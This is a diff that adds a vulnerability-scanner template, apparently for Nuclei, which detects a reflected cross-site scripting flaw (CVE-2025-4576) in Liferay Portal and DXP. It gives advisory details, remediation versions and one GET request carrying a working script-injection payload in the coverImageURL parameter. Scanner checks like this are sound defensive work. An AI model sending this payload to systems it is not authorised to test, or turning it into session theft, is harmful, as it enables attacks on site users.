@@ -1,0 +1,41 @@
+id: vt-2025-4576
+
+info:
+  name: Liferay Portal & DXP - Cross-Site Scripting
+  author: xtr0nix
+  severity: medium
+  description: |
+    Liferay Portal 7.4.0 through 7.4.3.133 and Liferay DXP 2024.Q1.1 through 2025.Q1.4 contain a reflected XSS caused by improper sanitization in entry_cover_image_caption.jsp, letting remote non-authenticated attackers inject JavaScript.
+  impact: |
+    Remote attackers can execute arbitrary JavaScript in users' browsers, leading to session hijacking or other client-side attacks.
+  remediation: |
+    Update to a release that ships blogs-web 6.0.139 or later (DXP 2024.Q1.16, 2025.Q1.5, 2025.Q2.0).
+  reference:
+    - https://vulnerabletarget.com/VT-2025-4576
+    - https://liferay.dev/portal/security/known-vulnerabilities/-/asset_publisher/jekt/content/CVE-2025-4576
+    - https://github.com/advisories/GHSA-6qcg-28jh-hm7r
+    - https://nvd.nist.gov/vuln/detail/CVE-2025-4576
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+    cvss-score: 6.1
+    cve-id: CVE-2025-4576
+    cwe-id: CWE-79
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: liferay
+    product: liferay_portal
+  tags: cve,cve2025,xss,liferay,portal,dxp,kev
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/o/blogs-web/blogs/entry_cover_image_caption.jsp?coverImageURL=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "<script>alert(document.domain)</script>", "background-image")'
+          - 'contains(content_type, "text/html")'
+          - 'status_code == 200'
+        condition: and
